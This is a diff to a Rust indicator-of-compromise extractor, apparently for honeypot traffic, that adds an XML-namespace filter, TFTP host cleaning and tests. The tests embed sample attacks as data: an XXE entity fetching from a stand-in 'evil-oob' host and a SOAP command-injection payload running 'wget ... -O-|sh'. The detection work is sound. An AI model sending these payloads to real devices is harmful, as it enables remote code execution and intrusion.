@@ -63,6 +63,40 @@ fn split_raw_http(raw: &str) -> Option<(&str, &str, &str)> {
     }
 }
 
+/// Extract `(http_path, user_agent)` from raw bytes if they start with a valid HTTP/1.x request.
+pub fn parse_raw_http_metadata(raw: &[u8]) -> Option<(String, Option<String>)> {
+    let hdr_end = raw
+        .windows(4)
+        .position(|w| w == b"\r\n\r\n")
+        .or_else(|| raw.windows(2).position(|w| w == b"\n\n"))
+        .unwrap_or(raw.len());
+    let header_text = std::str::from_utf8(&raw[..hdr_end]).ok()?;
+    let (first_line, headers, _) = split_raw_http(header_text)?;
+
+    let path = first_line.split_whitespace().nth(1)?;
+    if path.is_empty()
+        || path.len() > 2048
+        || !path.bytes().all(|b| (0x21..=0x7e).contains(&b))
+    {
+        return None;
+    }
+
+    let user_agent = headers
+        .lines()
+        .skip(1)
+        .find(|l| l.to_ascii_lowercase().starts_with("user-agent:"))
+        .and_then(|l| l.split_once(':'))
+        .map(|(_, v)| v.trim())
+        .filter(|v| {
+            !v.is_empty()
+                && v.len() <= 512
+                && v.bytes().all(|b| (0x20..=0x7e).contains(&b))
+        })
+        .map(|v| v.to_string());
+
+    Some((path.to_string(), user_agent))
+}
+
 fn scan_http_parts(
     path: &str,
     headers_for_jndi: &str,
@@ -310,6 +344,7 @@ fn is_benign_ioc_host(host: &str, full_url: &str) -> bool {
         "upnp.org",
         "purenetworks.com",
         "schemas.microsoft.com",
+        "virtualbox.org",
         // Benign scanner, crawler, and uptime monitor info URLs
         "censys.io",
         "shodan.io",
@@ -327,6 +362,7 @@ fn is_benign_ioc_host(host: &str, full_url: &str) -> bool {
         "duckduckgo.com",
         "bing.com",
         "check-host.net",
+        "modat.io",
     ];
 
     if BENIGN_DOMAINS.iter().any(|d| host_matches_domain(host, d)) {
@@ -338,6 +374,99 @@ fn is_benign_ioc_host(host: &str, full_url: &str) -> bool {
     }
 
     false
+}
+
+/// Returns true when `url_start` sits inside an XML namespace or schema attribute value
+/// (`xmlns="..."`, `xmlns:prefix="..."`, `targetNamespace="..."`, `schemaLocation="..."`),
+/// which are syntactic identifiers rather than attacker C2/dropper URLs.
+/// Real XML exploits (XXE `SYSTEM "..."` / `PUBLIC "..."` and SOAP body command injection)
+/// remain unaffected and are still captured.
+fn is_xml_namespace_attr(text: &str, url_start: usize) -> bool {
+    let prefix = &text[..url_start];
+    let Some(lt) = prefix.rfind('<') else {
+        return false;
+    };
+    let tag_slice = &prefix[lt + 1..];
+    if tag_slice.contains('>') {
+        return false;
+    }
+
+    let mut in_quote: Option<u8> = None;
+    let mut active_attr = "";
+    let mut pending_attr = "";
+    let mut saw_eq = false;
+    let mut token_start: Option<usize> = None;
+
+    for (idx, &b) in tag_slice.as_bytes().iter().enumerate() {
+        if let Some(q) = in_quote {
+            if b == q {
+                in_quote = None;
+                active_attr = "";
+                pending_attr = "";
+                saw_eq = false;
+            }
+        } else if b == b'"' || b == b'\'' {
+            in_quote = Some(b);
+            active_attr = if saw_eq { pending_attr } else { "" };
+            pending_attr = "";
+            saw_eq = false;
+            token_start = None;
+        } else if b == b'=' {
+            if let Some(ts) = token_start.take() {
+                pending_attr = &tag_slice[ts..idx];
+            }
+            saw_eq = true;
+        } else if b.is_ascii_whitespace() {
+            if let Some(ts) = token_start.take() {
+                pending_attr = &tag_slice[ts..idx];
+            }
+        } else if b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-' | b':' | b'.') {
+            if saw_eq {
+                saw_eq = false;
+                pending_attr = "";
+            }
+            if token_start.is_none() {
+                token_start = Some(idx);
+            }
+        } else {
+            token_start = None;
+            pending_attr = "";
+            saw_eq = false;
+        }
+    }
+
+    if in_quote.is_none() || active_attr.is_empty() {
+        return false;
+    }
+
+    let attr = active_attr.to_ascii_lowercase();
+    attr == "xmlns"
+        || attr.starts_with("xmlns:")
+        || attr == "targetnamespace"
+        || attr == "schemalocation"
+        || attr.ends_with(":schemalocation")
+}
+
+/// Sanitize and validate a TFTP host argument (optional `:port`), rejecting local paths or shell vars.
+pub fn clean_tftp_host(raw: &str) -> Option<&str> {
+    let trimmed = raw.trim_matches(|c: char| matches!(c, '(' | ')' | '\'' | '"' | '`' | ','));
+    if trimmed.is_empty() || trimmed.starts_with('.') || trimmed.contains('$') {
+        return None;
+    }
+    if let Some((host, port)) = trimmed.rsplit_once(':') {
+        if !port.is_empty() && port.bytes().all(|b| b.is_ascii_digit()) {
+            return if is_valid_ioc_host(host) {
+                Some(trimmed)
+            } else {
+                None
+            };
+        }
+    }
+    if is_valid_ioc_host(trimmed) {
+        Some(trimmed)
+    } else {
+        None
+    }
 }
 
 fn extract_urls(
@@ -388,7 +517,7 @@ fn extract_urls(
         }
 
         let raw_url = rest[..end].trim_end_matches([',', '.']);
-        if raw_url.len() > scheme.len() + 2 {
+        if raw_url.len() > scheme.len() + 2 && !is_xml_namespace_attr(text, start) {
             let host_part = raw_url[scheme.len()..]
                 .split(['/', ':', '?'])
                 .next()
@@ -455,18 +584,12 @@ fn extract_tftp_commands(
                         _ => i += 1,
                     }
                 }
-                if let Some(h) = host {
-                    if !h.starts_with('.')
-                        && !h.starts_with('$')
-                        && !h.contains('$')
-                        && (h.contains('.') || h.contains(':'))
-                    {
-                        let val = match remote_file {
-                            Some(f) => format!("tftp://{}/{}", h, f.trim_start_matches('/')),
-                            None => format!("tftp://{}", h),
-                        };
-                        push_ioc(items, seen, "url", val, Some("tftp".to_string()));
-                    }
+                if let Some(h) = host.and_then(clean_tftp_host) {
+                    let val = match remote_file {
+                        Some(f) => format!("tftp://{}/{}", h, f.trim_start_matches('/')),
+                        None => format!("tftp://{}", h),
+                    };
+                    push_ioc(items, seen, "url", val, Some("tftp".to_string()));
                 }
             }
         }
@@ -646,5 +769,63 @@ mod tests {
         let tftp_iocs = extract_iocs(tftp_cmd);
         assert_eq!(tftp_iocs.len(), 1);
         assert_eq!(tftp_iocs[0].value, "tftp://198.51.100.9/arm7");
+    }
+
+    #[test]
+    fn ignores_xml_namespace_uris_but_keeps_xxe_and_soap_rce() {
+        // Exact production nerva/1.0 VirtualBox SOAP probe + arbitrary custom vendor namespaces
+        let vbox_probe = concat!(
+            "POST / HTTP/1.1\r\n",
+            "Host: 35.212.148.194:8500\r\n",
+            "User-Agent: nerva/1.0\r\n",
+            "Content-Type: text/xml; charset=utf-8\r\n\r\n",
+            "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n",
+            "<SOAP-ENV:Envelope xmlns:SOAP-ENV=\"http://schemas.xmlsoap.org/soap/envelope/\"\n",
+            "  xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\"\n",
+            "  xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\"\n",
+            "  xmlns:vbox=\"http://www.virtualbox.org/\"\n",
+            "  xmlns:custom=\"http://vendor-ns.example.test/api\"\n",
+            "  xsi:schemaLocation=\"http://ns1.example.test/a http://ns2.example.test/b.xsd\">\n",
+            "  <SOAP-ENV:Body>\n",
+            "    <vbox:IVirtualBox_getVersion><_this></_this></vbox:IVirtualBox_getVersion>\n",
+            "  </SOAP-ENV:Body>\n",
+            "</SOAP-ENV:Envelope>"
+        );
+        assert!(extract_iocs_for_event("fmtp", "Connection", None, Some(vbox_probe)).is_empty());
+
+        // XXE SYSTEM entity MUST still be captured
+        let xxe_probe = concat!(
+            "POST /api HTTP/1.1\r\nHost: 192.0.2.10\r\n\r\n",
+            "<?xml version=\"1.0\"?>",
+            "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil-oob.test/exfil.dtd\">]>",
+            "<root xmlns:v=\"http://vendor.test/ns\">&xxe;</root>"
+        );
+        let xxe_iocs = extract_iocs_for_event("http", "POST /api", Some("/api"), Some(xxe_probe));
+        assert_eq!(xxe_iocs.len(), 1);
+        assert_eq!(xxe_iocs[0].value, "http://evil-oob.test/exfil.dtd");
+
+        // SOAP body command injection (e.g. Mirai TR-064/HNAP) MUST still be captured
+        let soap_rce = concat!(
+            "POST /HNAP1/ HTTP/1.1\r\nHost: 192.0.2.10\r\n\r\n",
+            "<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:u=\"http://vendor.test/soap\">",
+            "<s:Body><u:SetNTP><NewNTP>`wget http://198.51.100.77/m.sh -O-|sh`</NewNTP></s:Body></s:Envelope>"
+        );
+        let rce_iocs = extract_iocs_for_event("http-alt", "Connection", None, Some(soap_rce));
+        assert_eq!(rce_iocs.len(), 1);
+        assert_eq!(rce_iocs[0].value, "http://198.51.100.77/m.sh");
+    }
+
+    #[test]
+    fn parses_raw_http_metadata_and_cleans_tftp_hosts() {
+        let raw = b"GET /wp-login.php HTTP/1.1\r\nHost: 1.2.3.4:8080\r\nUser-Agent: ModatScanner/1.2 (+https://modat.io/)\r\n\r\n";
+        let (path, ua) = parse_raw_http_metadata(raw).unwrap();
+        assert_eq!(path, "/wp-login.php");
+        assert_eq!(ua.as_deref(), Some("ModatScanner/1.2 (+https://modat.io/)"));
+        assert!(parse_raw_http_metadata(b"\x16\x03\x01\x00\x20binary").is_none());
+
+        assert_eq!(clean_tftp_host(".x"), None);
+        assert_eq!(clean_tftp_host("$host"), None);
+        assert_eq!(clean_tftp_host("phubotnet.duckdns.org)"), Some("phubotnet.duckdns.org"));
+        assert_eq!(clean_tftp_host("198.51.100.9:69"), Some("198.51.100.9:69"));
     }
 }
